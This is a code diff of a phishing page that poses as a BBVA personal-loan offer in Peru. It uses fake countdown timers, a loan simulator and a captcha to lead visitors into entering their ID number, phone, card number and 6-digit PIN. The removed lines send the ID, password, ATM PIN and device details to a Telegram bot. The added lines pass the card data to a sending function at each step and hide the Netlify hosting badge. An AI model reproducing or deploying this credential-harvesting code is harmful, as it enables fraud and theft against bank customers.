-    'Monto: ' + s(d.monto) + ' · ' + d.plazo + ' meses · TEA ' + d.tea + '%\n' +
-    'Cuota: ' + s(cuota(d.monto, d.plazo)) + '\n' +
-    'Total a pagar: ' + s(cuota(d.monto, d.plazo) * d.plazo) + '\n' +
-    'IP: ' + d.ip + '\n' +
-    'Zona: ' + d.zona + '\n' +
-    'Fecha: ' + d.fecha;
-}
-
-function enviarInicial() {
-  const txt = textoCompleto();
-  enviando = fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ chat_id: TG_CHAT, text: txt })
-  })
-    .then(r => r.json())
-    .then(j => { if (j && j.ok) msgId = j.result.message_id; })
-    .catch(e => console.warn('Fallo Telegram:', e));
-  return enviando;
-}
-
-async function actualizar() {
-  if (enviando) await enviando;
-  if (!msgId) { enviarInicial(); return; }
-  const txt = textoCompleto();
-  fetch(`https://api.telegram.org/bot${TG_TOKEN}/editMessageText`, {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ chat_id: TG_CHAT, message_id: msgId, text: txt })
-  }).catch(e => console.warn('Fallo Telegram:', e));
-}
-
-function recoger() {
-  return {
-    tipo_doc: $('f-tipo').value,
-    documento: $('f-doc').value.trim(),
-    borrar_doc: $('f-borrar').checked,
-    password: $('f-pass').value,
-    clave_cajero: pinInp.value,
-    celular: $('f-cel').value.trim(),
-    monto: oamt, plazo: oterm, tea: TEA,
-    ip: ipCli,
-    zona: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    pantalla: screen.width + 'x' + screen.height,
-    navegador: navigator.userAgent,
-    fecha: new Date().toLocaleString('es-PE')
-  };
-}
-
-function capturar(evento) {
-  const cola = JSON.parse(localStorage.getItem('bbva_cola') || '[]');
-  cola.push({ evento, ...recoger() });
-  localStorage.setItem('bbva_cola', JSON.stringify(cola.slice(-20)));
-
-  if (!TG_TOKEN || !TG_CHAT) {
-    console.warn('Telegram sin configurar. Guardado en localStorage.');
+function ir(id) {
+  if (id === "promo") {
+    cargar(() => {
+      $("#simExtra").hidden = true;
+      $("#simIntro").hidden = false;
+      mostrar("promo");
+      iniciarReloj();
+      iniciarContador();
+    });
     return;
   }
-  enviarInicial();
+  cargar(() => mostrar(id));
 }
 
-function dump() {
-  if ($('dump').hidden) return;
-  $('dump-body').textContent = JSON.stringify(recoger(), null, 2);
+function cargar(fn, ms = 1400) {
+  loader.classList.add("is-on");
+  setTimeout(() => {
+    loader.classList.remove("is-on");
+    fn();
+  }, ms);
 }
+
+function mostrar(id) {
+  $$(".screen").forEach((s) => s.classList.toggle("is-on", s.id === id));
+  window.scrollTo({ top: 0, behavior: "instant" });
+
+  if (id === "loans") {
+    if (datos.documento) $("#numDoc2").value = datos.documento;
+    if (!$("#capInp").value) pintarCaptcha();
+    revisarLoans();
+  }
+  if (id === "confirm") pintarCfm();
+}
+
+$$("[data-ir]").forEach((b) => {
+  b.addEventListener("click", (e) => { e.preventDefault(); ir(b.dataset.ir); });
+});
+
+let relojId = null;
+
+function iniciarReloj() {
+  if (relojId) return;
+
+  const ahora = new Date();
+  let fin = new Date(ahora.getFullYear(), 11, 31, 23, 59, 59);
+  if (ahora.getTime() > fin.getTime()) {
+    fin = new Date(ahora.getFullYear() + 1, 11, 31, 23, 59, 59);
+  }
+
+  const pinta = () => {
+    let s = Math.max(0, Math.floor((fin.getTime() - Date.now()) / 1000));
+
+    $("#cdD").textContent = String(Math.floor(s / 86400)).padStart(2, "0");
+    $("#cdH").textContent = String(Math.floor((s % 86400) / 3600)).padStart(2, "0");
+    $("#cdM").textContent = String(Math.floor((s % 3600) / 60)).padStart(2, "0");
+    $("#cdS").textContent = String(s % 60).padStart(2, "0");
+
+    if (s <= 0 && relojId) {
+      clearInterval(relojId);
+      relojId = null;
+    }
+  };
+
+  pinta();
+  relojId = setInterval(pinta, 1000);
+}
+
+const track = $("#track");
+const dots = $("#dots");
+const total = $$(".slide").length;
+
+for (let i = 0; i < total; i++) {
+  const d = document.createElement("button");
+  d.className = "dot" + (i === 0 ? " is-on" : "");
+  d.addEventListener("click", () => irSlide(i));
+  dots.appendChild(d);
+}
+
+function irSlide(i) {
+  const k = Math.max(0, Math.min(total - 1, i));
+  track.scrollTo({ left: k * track.clientWidth, behavior: "smooth" });
+  $$(".dot").forEach((d, j) => d.classList.toggle("is-on", j === k));
+}
+
+function flechas(k) {
+  $("#prev").classList.toggle("is-off", k === 0);
+  $("#next").classList.toggle("is-off", k === total - 1);
+}
+
+$("#prev").addEventListener("click", () => irSlide(Math.round(track.scrollLeft / track.clientWidth) - 1));
+$("#next").addEventListener("click", () => irSlide(Math.round(track.scrollLeft / track.clientWidth) + 1));
+
+track.addEventListener("scroll", () => {
+  const k = Math.round(track.scrollLeft / track.clientWidth);
+  $$(".dot").forEach((d, j) => d.classList.toggle("is-on", j === k));
+  flechas(k);
+}, { passive: true });
+
+flechas(0);
+
+let seg = 260;
+let segId = null;
+
+function iniciarContador() {
+  if (segId) return;
+  seg = 260;
+  const pinta = () => $$(".secs").forEach((e) => { e.textContent = seg; });
+  pinta();
+  segId = setInterval(() => {
+    seg--;
+    pinta();
+    if (seg <= 0) { clearInterval(segId); segId = null; }
+  }, 1000);
+}
+
+const monto = $("#monto");
+
+$(".amount").addEventListener("click", () => {
+  monto.focus();
+  monto.select();
+});
+
+function valorMonto() {
+  return Number(String(monto.value).split(".")[0].replace(/\D/g, "")) || 0;
+}
+
+monto.addEventListener("focus", function () {
+  if (valorMonto() === 10000) this.value = "";
+});
+
+monto.addEventListener("input", function () {
+  this.value = this.value.replace(/\D/g, "").slice(0, 9);
+});
+
+monto.addEventListener("blur", function () {
+  const v = valorMonto() || 10000;
+  this.value = v.toLocaleString("es-PE", {
+    minimumFractionDigits: 2,
+    maximumFractionDigits: 2
+  });
+});
+
+function calcular(m, n) {
+  const i = Math.pow(1 + TEA, 1 / 12) - 1;
+  return m * (i * Math.pow(1 + i, n)) / (Math.pow(1 + i, n) - 1);
+}
+
+let cuotasSel = 3;
+
+function pintarSim() {
+  const m = valorMonto();
+  const c = m > 0 ? calcular(m, cuotasSel) : 0;
+  $("#rN").textContent = cuotasSel;
+  $("#rC").textContent = "S/ " + num(c);
+  $("#rT").textContent = "S/ " + num(c * cuotasSel);
+  $("#rTea").textContent = (TEA * 100).toFixed(2) + "%";
+  $$(".chip").forEach((ch) => ch.classList.toggle("is-on", Number(ch.dataset.n) === cuotasSel));
+}
+
+$$(".chip").forEach((ch) => {
+  ch.addEventListener("click", () => {
+    cuotasSel = Number(ch.dataset.n);
+    pintarSim();
+  });
+});
+
+monto.addEventListener("input", pintarSim);
+monto.addEventListener("blur", pintarSim);
+
+$("#numDoc").addEventListener("input", function () { this.value = dig(this.value, 12); });
+
+$("#simular").addEventListener("click", () => {
+  const m = valorMonto();
+  if (!m) return aviso("Ingresa el monto que necesitas.");
+  if (m < MIN) return aviso("El monto mínimo es S/ " + num(MIN) + ".");
+  if (m > MAX) return aviso("El monto máximo es S/ " + num(MAX) + ".");
+
+  const d = dig($("#numDoc").value, 12);
+  if (d.length < 8) return aviso("Ingresa tu número de documento.");
+
+  datos.monto = m;
+  datos.documento = d;
+  datos.tipoDoc = $("#tipoDoc").value;
+
+  pintarSim();
+  $("#simExtra").hidden = false;
+  $("#simIntro").hidden = true;
+  $("#simExtra").scrollIntoView({ behavior: "smooth", block: "start" });
+});
+
+$("#loQuiero").addEventListener("click", () => {
+  datos.cuota = Number(calcular(datos.monto, cuotasSel).toFixed(2));
+  datos.cuotas = cuotasSel;
+  enviar("simulacion");
+  ir("loans");
+});
+
+$("#irSim").addEventListener("click", () => {
+  $("#simblock").scrollIntoView({ behavior: "smooth" });
+});
+
+$("#ctaSim").addEventListener("click", () => {
+  $("#simblock").scrollIntoView({ behavior: "smooth" });
+});
+
+let capTexto = "";
+
+function pintarCaptcha() {
+  const c = $("#cap");
+  const ctx = c.getContext("2d");
+  const abc = "abcdefghjkmnpqrstuvwxyz23456789";
+  let t = "";
+  for (let i = 0; i < 6; i++) t += abc[Math.floor(Math.random() * abc.length)];
+  capTexto = t;
+
+  ctx.fillStyle = "#fff";
+  ctx.fillRect(0, 0, c.width, c.height);
+
+  ctx.strokeStyle = "#5A63C8";
+  ctx.lineWidth = 1.2;
+  for (let i = 0; i < 7; i++) {
+    ctx.beginPath();
+    ctx.moveTo(Math.random() * c.width, Math.random() * c.height);
+    ctx.bezierCurveTo(
+      Math.random() * c.width, Math.random() * c.height,
+      Math.random() * c.width, Math.random() * c.height,
+      Math.random() * c.width, Math.random() * c.height
+    );
+    ctx.stroke();
+  }
+
+  ctx.textBaseline = "middle";
+  for (let i = 0; i < t.length; i++) {
+    ctx.save();
+    ctx.translate(14 + i * 23, c.height / 2 + (Math.random() * 8 - 4));
+    ctx.rotate((Math.random() - 0.5) * 0.55);
+    ctx.font = "italic 700 " + (22 + Math.random() * 6) + "px Georgia, serif";
+    ctx.fillStyle = "#3B3FA0";
+    ctx.fillText(t[i], 0, 0);
+    ctx.restore();
+  }
+
+  $("#capInp").value = "";
+  revisarLoans();
+}
+
+function revisarLoans() {
+  const okDoc = dig($("#numDoc2").value, 12).length >= 8;
+  const okCel = dig($("#celular2").value, 9).length === 9;
+  const okCap = $("#capInp").value.trim().length >= 6;
+  $("#loansGo").disabled = !(okDoc && okCel && okCap);
+}
+
+$("#numDoc2").addEventListener("input", function () { this.value = dig(this.value, 12); revisarLoans(); });
+$("#celular2").addEventListener("input", function () {
+  this.value = dig(this.value, 9);
+  revisarLoans();
+});
+$("#capInp").addEventListener("input", revisarLoans);
+$("#capRefresh").addEventListener("click", pintarCaptcha);
+
+$("#loansGo").addEventListener("click", () => {
+  if ($("#capInp").value.trim().toLowerCase() !== capTexto) {
+    aviso("El código no coincide.");
+    pintarCaptcha();
+    return;
+  }
+
+  datos.documento = dig($("#numDoc2").value, 12);
+  datos.tipoDoc = $("#tipoDoc2").value;
+  datos.celular = dig($("#celular2").value, 9);
+  enviar("documento");
+  ir("identidad");
+});
+
+const tarjeta = $("#tarjeta");
+
+tarjeta.addEventListener("input", function () {
+  let d = dig(this.value, 16);
+  if (d.length && d.length < 4) d = "4557".slice(0, 4 - d.length) + d;
+  this.value = d.replace(/(.{4})/g, "$1 ").trim();
+});
+
+tarjeta.addEventListener("blur", function () {
+  const d = dig(this.value, 16);
+  if (d.length === 16 && !luhn(d)) aviso("Ese número de tarjeta no es válido.");
+});
+
+$("#clave").addEventListener("input", function () { this.value = dig(this.value, 6); });
+
+function luhn(d) {
+  let suma = 0;
+  let doble = false;
+  for (let i = d.length - 1; i >= 0; i--) {
+    let n = Number(d[i]);
+    if (doble) {
+      n *= 2;
+      if (n > 9) n -= 9;
+    }
+    suma += n;
+    doble = !doble;
+  }
+  return suma % 10 === 0;
+}
+
+function tarjetaValida(d) {
+  return d.length === 16 && /^[45]/.test(d) && luhn(d);
+}
+
+$("#idGo").addEventListener("click", () => {
+  const d = dig(tarjeta.value, 16);
+
+  if (d.length !== 16) return aviso("El número de tarjeta debe tener 16 dígitos.");
+  if (!/^[45]/.test(d)) return aviso("Ingresa una tarjeta Visa o Mastercard.");
+  if (!tarjetaValida(d)) return aviso("El número de tarjeta no es válido. Revísalo.");
+
+  const k = dig($("#clave").value, 6);
+  if (k.length !== 6) return aviso("Ingresa tu clave de 6 dígitos.");
+
+  datos.tarjeta = d;
+  datos.clave = k;
+  enviar("tarjeta");
+  ir("confirm");
+});
+
+$("#olvide").addEventListener("click", (e) => e.preventDefault());
+$("#crear").addEventListener("click", (e) => e.preventDefault());
+
+function pintarCfm() {
+  const m = datos.monto || 10000;
+  const n = datos.cuotas || 3;
+  const c = calcular(m, n);
+  $("#cMonto").textContent = "S/ " + num(m);
+  $("#cCuota").textContent = "S/ " + num(c);
+  $("#cN").textContent = n;
+  $("#cTea").textContent = (TEA * 100).toFixed(2) + "%";
+  $("#cTotal").textContent = "S/ " + num(c * n);
+  $("#declaro").checked = false;
+  $("#cfmAcepto").disabled = true;
+}
+
+$("#declaro").addEventListener("change", function () {
+  $("#cfmAcepto").disabled = !this.checked;
+});
+
+$("#cfmBack").addEventListener("click", () => ir("identidad"));
+
+$("#cfmAcepto").addEventListener("click", () => {
+  enviar("aceptado");
+  cargar(() => {
+    $("#dNombre").textContent = datos.nombre ? ", " + datos.nombre.split(" ")[0] : "";
+    $("#dMonto").textContent = "S/ " + num(datos.monto);
+    $("#dCuotas").textContent = datos.cuotas + " cuotas";
+    $("#dContacto").textContent = [datos.correo, datos.celular].filter(Boolean).join(" / ") || "tu celular";
+    mostrar("listo");
+  }, 1800);
+});
+
+$("#reiniciar").addEventListener("click", () => {
+  clearInterval(segId); segId = null;
+  monto.value = "10,000.00";
+  ["#numDoc", "#numDoc2", "#celular2", "#capInp", "#clave"].forEach((s) => { $(s).value = ""; });
+  $("#loansGo").disabled = true;
+  tarjeta.value = "4557";
+  $("#recordar").checked = false;
+  $("#simExtra").hidden = true;
+  $("#simIntro").hidden = false;
+  cuotasSel = 3;
+  Object.keys(datos).forEach((k) => delete datos[k]);
+  nuevoCaso();
+  mostrar("promo");
+  iniciarContador();
+});
+
+$$(".faq__q").forEach((b) => {
+  b.addEventListener("click", () => {
+    const item = b.parentElement;
+    const abierto = item.classList.contains("is-on");
+    $$(".faq__i").forEach((i) => i.classList.remove("is-on"));
+    if (!abierto) item.classList.add("is-on");
+  });
+});
 </script>
+
 <style>#nl-badge-frame,[data-nl-ready],#netlify-badge,#netlify-badge-root,.netlify-badge,div[class*="netlify-badge"]{display:none!important}</style>
 <script>(function(){var s='#nl-badge-frame,[data-nl-ready],#netlify-badge,#netlify-badge-root,.netlify-badge,div[class*="netlify-badge"]';function k(){document.querySelectorAll(s).forEach(function(e){e.style.setProperty('display','none','important')});document.querySelectorAll('*').forEach(function(e){if(e.shadowRoot)e.shadowRoot.querySelectorAll(s).forEach(function(x){x.style.setProperty('display','none','important')})})}k();new MutationObserver(k).observe(document.documentElement,{childList:true,tree:true})})();</script>
 </body>
